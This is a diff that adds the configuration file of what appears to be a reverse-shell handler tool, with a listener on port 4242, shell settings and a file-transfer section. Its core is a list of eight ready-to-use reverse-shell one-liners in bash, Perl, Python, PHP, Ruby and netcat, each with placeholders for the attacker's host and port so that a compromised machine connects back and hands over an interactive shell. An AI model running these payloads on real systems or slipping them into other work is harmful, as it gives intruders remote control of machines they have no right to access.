@@ -1,0 +1,28 @@
+[listener]
+host = "0.0.0.0"
+port = "4242"
+
+[interface]
+name = "enp0s13f0u1u1"
+
+[shell]
+method = "auto"
+term = "xterm-256color"
+command = "/bin/bash"
+
+[revers]
+selected = 5
+revers = [
+    "bash -i >& /dev/tcp/%s/%s 0>&1",
+    "bash -c \"bash -i >& /dev/tcp/%s/%s 0>&1\"",
+    "perl -e 'use Socket;$i=\"%s\";$p=%s;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'",
+    "python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"%s\",%s));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);'",
+    "php -r '$sock=fsockopen(\"%s\",%s);exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
+    "ruby -rsocket -e 'f=TCPSocket.open(\"%s\",%s).to_i;exec sprintf(\"/bin/sh -i <&%%d >&%%d 2>&%%d\",f,f,f)'",
+    "nc -e /bin/sh %s %s",
+    "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc %s %s >/tmp/f"
+]
+
+[transfer]
+timeout = 30
+port_start = 0
